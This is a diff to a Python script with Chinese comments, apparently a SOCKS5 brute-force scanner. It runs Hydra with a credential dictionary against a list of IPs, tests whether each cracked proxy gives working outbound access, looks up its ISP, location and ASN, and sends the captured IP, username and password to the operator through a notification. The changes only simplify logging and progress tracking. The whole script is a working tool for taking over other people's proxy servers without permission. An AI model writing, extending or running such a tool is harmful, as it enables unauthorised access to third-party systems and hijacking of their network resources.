@@ -47,8 +47,12 @@ STAGE_START = time.time()
 
 
 def log(msg):
-    """打印 + 写日志文件（带时间戳，每行立即落盘，中断也不丢）。"""
-    line = f"[{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}] {msg}"
+    """打印 + 写日志文件（每行立即落盘，中断也不丢）。
+
+    简洁版：时间只留时:分:秒，一个 IP 正常只记一行结果。
+    卡在哪不靠日志刷屏，靠 s5hydra_current.txt（见 set_stage）。
+    """
+    line = f"{datetime.now().strftime('%H:%M:%S')} {msg}"
     print(line, flush=True)
     try:
         with open(LOG_PATH, "a", encoding="utf-8") as f:
@@ -58,33 +62,33 @@ def log(msg):
         pass
 
 
+def _write_current():
+    """更新当前状态文件（不写日志、不打印，安静）。"""
+    try:
+        with open(CURRENT_PATH, "w", encoding="utf-8") as f:
+            f.write(f"{datetime.now().strftime('%H:%M:%S')} {CURRENT_IP} | {CURRENT_STAGE}\n")
+            if TOTAL_IPS:
+                f.write(f"进度 {CURRENT_IDX}/{TOTAL_IPS} 已完成 {FINISHED_IPS} 个 成功 {SUCCESS_COUNT} 个\n")
+            f.write(f"该阶段已耗时 {time.time() - STAGE_START:.0f}s\n")
+    except OSError:
+        pass
+
+
 def set_stage(ip, stage, idx=0):
-    """切换阶段：记下当前 IP/阶段/开始时间，写日志 + 更新当前状态文件。"""
+    """切换阶段：只更新 s5hydra_current.txt，不写日志。"""
     global CURRENT_IP, CURRENT_STAGE, CURRENT_IDX, STAGE_START
     CURRENT_IP, CURRENT_STAGE, CURRENT_IDX = ip, stage, idx
     STAGE_START = time.time()
-    try:
-        with open(CURRENT_PATH, "w", encoding="utf-8") as f:
-            f.write(f"时间: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n")
-            f.write(f"当前 IP: {ip}\n")
-            f.write(f"阶段: {stage}\n")
-            if TOTAL_IPS:
-                f.write(f"进度: {idx}/{TOTAL_IPS}（已完成 {FINISHED_IPS} 个）\n")
-            f.write("说明: 日志文件 s5hydra_run.log 的最后几行就是卡住的位置。\n")
-    except OSError:
-        pass
-    log(f"[阶段] {ip} | {stage}")
+    _write_current()
 
 
 async def heartbeat():
-    """每 60 秒记一行心跳：还在跑、卡在哪个 IP/阶段、该阶段已耗时多久。"""
+    """每 60 秒只刷新 s5hydra_current.txt（不写日志），证明还活着、卡在哪。"""
     while True:
         await asyncio.sleep(HEARTBEAT_SECONDS)
         if CURRENT_IP:
-            elapsed = time.time() - STAGE_START
-            log(f"[心跳] 仍在处理 {CURRENT_IP} | 阶段: {CURRENT_STAGE} | "
-                f"该阶段已耗时 {elapsed:.0f}s | 进度 {CURRENT_IDX}/{TOTAL_IPS} "
-                f"（已完成 {FINISHED_IPS} 个，成功 {SUCCESS_COUNT} 个）")
+            _write_current()
+
 
 def load_resources():
     """加载 IP 列表，字典交由 Hydra 直接读取。
@@ -229,9 +233,7 @@ async def run_hydra(ip_info):
     ip = ip_info['ip']
     port = ip_info['port']
     
-    set_stage(f"{ip}:{port}", "Hydra 爆破中（最长等 5 分钟）", CURRENT_IDX)
-    hydra_start = time.time()
-    log(f"[Hydra 开始] {ip}:{port} | 字典: {COMBO_FILE} | 并发 20")
+    set_stage(f"{ip}:{port}", "Hydra爆破中", CURRENT_IDX)
 
     cmd = [
         "hydra", "-C", COMBO_FILE, "-s", port, 
@@ -248,11 +250,10 @@ async def run_hydra(ip_info):
         stdout, _ = await asyncio.wait_for(process.communicate(), timeout=300)  # 5分钟超时
     except asyncio.TimeoutError:
         process.kill()
-        log(f"⚠️ IP {ip} Hydra 爆破超时 (5min)，已终止。")
+        ip_info['hydra_timeout'] = True
         return None
 
     output = stdout.decode('utf-8', errors='ignore')
-    log(f"[Hydra 结束] {ip}:{port} | 耗时 {time.time() - hydra_start:.1f}s")
 
     for line in output.splitlines():
         if "login:" in line and "password:" in line:
@@ -262,36 +263,28 @@ async def run_hydra(ip_info):
     return None
 
 async def process_ip(ip_info, current_idx, total_ips):
+    """一个 IP 只记一行日志：进度 IP:端口 结果。中间阶段只写 current 文件。"""
     global FINISHED_IPS, SUCCESS_COUNT
-    
-    log(f"▶️ [进度: {current_idx}/{total_ips}] 开始扫描 IP: {ip_info['ip']}:{ip_info['port']}")
-    set_stage(f"{ip_info['ip']}:{ip_info['port']}", "开始扫描", current_idx)
-
+    set_stage(f"{ip_info['ip']}:{ip_info['port']}", "Hydra爆破中", current_idx)
     credentials = await run_hydra(ip_info)
-    
+
+    result = None
     if credentials:
         user, pwd = credentials
-        log(f"[Hydra 命中] {ip_info['ip']}:{ip_info['port']} | 账号: {user}（密码不记日志）")
-        set_stage(f"{ip_info['ip']}:{ip_info['port']}", "验证出口（测速）", current_idx)
-        
+        set_stage(f"{ip_info['ip']}:{ip_info['port']}", "验证出口", current_idx)
         is_valid, latency, p_url = await verify_and_speedtest(ip_info['ip'], ip_info['port'], user, pwd)
-        
         if is_valid:
-            # === 获取IP类型与ISP/归属地信息 ===
-            set_stage(f"{ip_info['ip']}:{ip_info['port']}", "指纹识别（查归属地/ASN）", current_idx)
+            set_stage(f"{ip_info['ip']}:{ip_info['port']}", "查归属地/ASN", current_idx)
             ip_type, real_isp, geo_country, geo_city, geo_asn = await get_ip_type(ip_info['ip'])
-            # 文件里没有 / 是"未知"的字段，用在线查询补上；文件里已有的优先保留
             if ip_info.get("country") in (None, "", "未知") and geo_country != "未知":
                 ip_info["country"] = geo_country
             if ip_info.get("city") in (None, "", "未知") and geo_city != "未知":
                 ip_info["city"] = geo_city
             if ip_info.get("asn") in (None, "", "未知") and geo_asn != "未知":
                 ip_info["asn"] = geo_asn
-            print(f"🌍 归属地: {ip_info['country']} {ip_info['city']} | ASN: {ip_info['asn']}")
-            
             SUCCESS_COUNT += 1
-            log(f"✅ 节点完全可用! {ip_info['ip']}:{ip_info['port']} [{latency:.1f}ms] | {ip_type} | {ip_info['country']} {ip_info['city']} | {ip_info['asn']}")
-            
+            asn_short = str(ip_info['asn']).split()[0] if ip_info.get('asn') else "未知"
+            result = f"✅ {latency:.0f}ms {ip_info['country']} {asn_short}"
             report = (
                 f"【获取到socks5】\n"
                 f"IP：{ip_info['ip']}\n"
@@ -308,12 +301,15 @@ async def process_ip(ip_info, current_idx, total_ips):
             )
             await send_notify(report)
         else:
-            log(f"❌ 虚假节点: {ip_info['ip']}:{ip_info['port']} 鉴权通过，但无实际网络出口权限。")
+            result = "❌ 假节点"
+    elif ip_info.get('hydra_timeout'):
+        result = "⏱ Hydra超时"
     else:
-        log(f"⚪ 爆破完毕: {ip_info['ip']}:{ip_info['port']} 未找到匹配的账号密码。")
-        
+        result = "⚪ 无账号"
+
     FINISHED_IPS += 1
-    log(f"[完成] {ip_info['ip']}:{ip_info['port']} | 已完成 {FINISHED_IPS}/{total_ips} | 成功 {SUCCESS_COUNT} 个")
+    log(f"{current_idx}/{total_ips} {ip_info['ip']}:{ip_info['port']} {result}")
+
 
 async def status_reporter():
     """定时汇报"""
@@ -334,14 +330,9 @@ async def main():
         print(f"❌ 错误: 找不到字典文件 {COMBO_FILE}，请确认已创建！")
         return
         
-    log("=" * 50)
-    log("🚀 SOCKS5 爆破扫描器 (V4 带类型侦测)")
-    log(f"📅 启动时间: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}")
     ips = load_resources()
     TOTAL_IPS = len(ips)
-    log(f"📦 载入 IP: {TOTAL_IPS} 个 | 字典模式: user:pass")
-    log(f"📝 日志文件: {LOG_PATH}（每行立即落盘，中断后看最后几行就知道卡在哪）")
-    log("=" * 50)
+    log(f"开始 载入 {TOTAL_IPS} 个IP")
 
     if TOTAL_IPS == 0:
         log("❌ 错误：IP 列表为空。")
@@ -356,7 +347,7 @@ async def main():
 
             if idx < TOTAL_IPS:
                 cooldown_time = random.randint(3, 5)
-                set_stage(f"{ip_info['ip']}:{ip_info['port']}", f"冷却中（{cooldown_time}s 后下一个）", idx)
+                set_stage(f"{ip_info['ip']}:{ip_info['port']}", "冷却中", idx)
                 await asyncio.sleep(cooldown_time)
     except KeyboardInterrupt:
         remaining = ips[FINISHED_IPS:]
@@ -364,11 +355,8 @@ async def main():
         with open(remaining_path, 'w', encoding='utf-8') as f:
             for r in remaining:
                 f.write(f"{r['ip']}:{r['port']}\n")
-        log("=" * 50)
-        log(f"🛑 手动停止（Ctrl+C）| 已完成 {FINISHED_IPS}/{TOTAL_IPS} | 成功 {SUCCESS_COUNT} 个")
-        log(f"🛑 卡在: {CURRENT_IP} | 阶段: {CURRENT_STAGE}")
-        log(f"🛑 未处理完的 {len(remaining)} 个 IP 已保存至: {remaining_path}")
-        log("🛑 下次把剩余 IP 换成 socks5_list.txt 再跑即可继续；日志文件: " + LOG_PATH)
+        log(f"🛑 中断 已完成 {FINISHED_IPS}/{TOTAL_IPS} 成功 {SUCCESS_COUNT} 个 卡在 {CURRENT_IP} {CURRENT_STAGE}")
+        log(f"剩余 {len(remaining)} 个IP已存至 {REMAINING_FILE}")
         return
     except Exception:
         import traceback
@@ -376,12 +364,13 @@ async def main():
         log(traceback.format_exc())
         raise
 
+    set_stage("", "已完成", TOTAL_IPS)
     final_msg = f"🏁 **所有任务执行完毕**\n共处理 IP: {TOTAL_IPS}\n成功找到: {SUCCESS_COUNT} 个。"
-    log(final_msg)
+    log(f"完成 共 {TOTAL_IPS} 个 成功 {SUCCESS_COUNT} 个")
     await send_notify(final_msg, title="🏁 爆破任务完成")
 
 if __name__ == "__main__":
     try:
         asyncio.run(main())
     except KeyboardInterrupt:
-        log(f"🛑 手动停止脚本。| 已完成 {FINISHED_IPS}/{TOTAL_IPS} | 成功 {SUCCESS_COUNT} 个 | 卡在: {CURRENT_IP} | 阶段: {CURRENT_STAGE}")
+        log(f"🛑 中断 已完成 {FINISHED_IPS}/{TOTAL_IPS} 成功 {SUCCESS_COUNT} 个 卡在 {CURRENT_IP} {CURRENT_STAGE}")
